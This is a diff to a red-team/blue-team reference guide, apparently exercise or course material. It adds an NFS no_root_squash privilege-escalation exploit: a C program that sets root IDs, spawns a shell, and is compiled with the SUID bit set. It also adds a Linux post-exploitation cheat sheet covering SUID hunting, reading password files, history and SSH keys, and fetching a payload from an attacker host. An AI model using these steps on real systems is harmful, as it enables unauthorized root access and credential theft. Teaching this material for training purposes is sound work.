@@ -1,6 +1,8 @@
 # Red Team vs. Blue Team Comprehensive Toolset
 
-This document provides a deep analysis and reference guide for every tool included in the exercise materials. It covers the full lifecycle of an engagement: Fingerprinting, Enumeration, Exploitation, and Post-Exploitation.
+This document provides a deep analysis and reference guide for some tools included in the exercise materials. It covers the full lifecycle of an engagement: Fingerprinting, Enumeration, Exploitation, and Post-Exploitation.
+
+It will be updated in the future, as this is a reference work that will be completed before graduation week.
 
 ## Phase 1: Network Reconnaissance and Fingerprinting
 
@@ -241,4 +243,183 @@ gcc -o exploit exploit.c
 # mount (NFS) If a target exposes an NFS share with no_root_squash, an attacker can mount it, write a SUID binary as root, and execute it on the target to gain privileges.
 # Mount a remote NFS share to a local directory
 mount -o rw <target_ip>:/remote/path /local/mount/point
+
+
+# Privilege escalation exploit
+int main() {
+    setgid(0);
+    setuid(0);
+    system("/bin/sh");
+    return 0;
+}
+
+# compiling instructions + SUID allowance
+# In the mounted folder
+gcc exploit.c -o exploit -w
+
+chmod +s exploit
+```
+
+## Useful linux commands
+Basic System Information
+
+    Hostname: 
+
+```bash 
+hostname
+```
+
+    System Info: 
+```bash 
+uname -a
+```
+    OS Release: 
+```bash 
+cat /etc/issue
+```
+    Env Variables: 
+```bash 
+env
+```
+Process Enumeration
+
+    All Processes: 
+```bash 
+    ps -A
+```
+    Process Tree: 
+```bash 
+    ps axjf
+```
+    Detailed Processes: 
+```bash 
+    ps aux
+```
+Network Enumeration
+
+    Interfaces: 
+```bash 
+    ifconfig 
+    ip addr
+```
+    Routing Table: 
+```bash 
+    ip route
+```
+    Listening Ports: 
+```bash 
+    netstat -l
+```
+    All TCP Ports: 
+```bash 
+    netstat -at
+```
+    All UDP Ports: 
+```bash 
+    netstat -au
+```
+    Statistics: 
+```bash 
+    netstat -s
+```
+    Service Info: 
+```bash 
+    netstat -tp
+```
+    Listening w/ PIDs: 
+```bash 
+    netstat -tulpn
+```
+    Socket Stats: 
+```bash 
+    ss -tulpn
+```
+    ARP Cache: 
+```bash 
+    arp -a
+```
+User & Group Enumeration
+
+    Current User: 
+```bash 
+    id
+```
+    Specific User: 
+```bash 
+    id <user>
+```
+    Logged in Users: 
+```bash 
+    w or last
+```
+    All Users: 
+```bash 
+    cat /etc/passwd
+```
+    All Groups: 
+```bash 
+    cat /etc/group
+```
+    Command History: 
+```bash 
+    history 
+    cat /home/<user>/.bash_history
+```
+Privilege Escalation Hunting
+
+    Sudo Permissions: 
+```bash 
+    sudo -l
+```
+    SUID Files: 
+```bash 
+    find / -perm -u=s -type f 2>/dev/null
+```
+    SGID Files: 
+```bash 
+    find / -perm -g=s -type f 2>/dev/null
+```
+    Capabilities: 
+```bash 
+    getcap -r / 2>/dev/null
+```
+    Writable Dirs: 
+```bash 
+    find / -writable -type d 2>/dev/null | cut -d "/" -f 2,3 | grep -v proc | sort -u
+```
+    Cron Jobs: 
+```bash 
+    cat /etc/crontab
+```
+    NFS Exports: 
+```bash 
+    cat /etc/exports
+```
+    Remote NFS: 
+```bash 
+    showmount -e <VICTIM_IP>
+```
+Sensitive File Hunting
+
+    Search "password": 
+```bash 
+    grep -iR "password" /var/www/ 2>/dev/null
+```
+    Find SSH Keys: 
+```bash 
+    find / -name id_rsa 2>/dev/null
+```
+File Transfer & Shell Stabilization
+
+    Python Server (Attacker): 
+```bash 
+    python3 -m http.server 80
+```
+    Download (Victim): 
+```bash 
+    wget http://<ATTACKER_IP>/exploit.sh
+```
+    Stabilize Shell: 
+```bash 
+python3 -c 'import pty; pty.spawn("/bin/bash")'
 ```
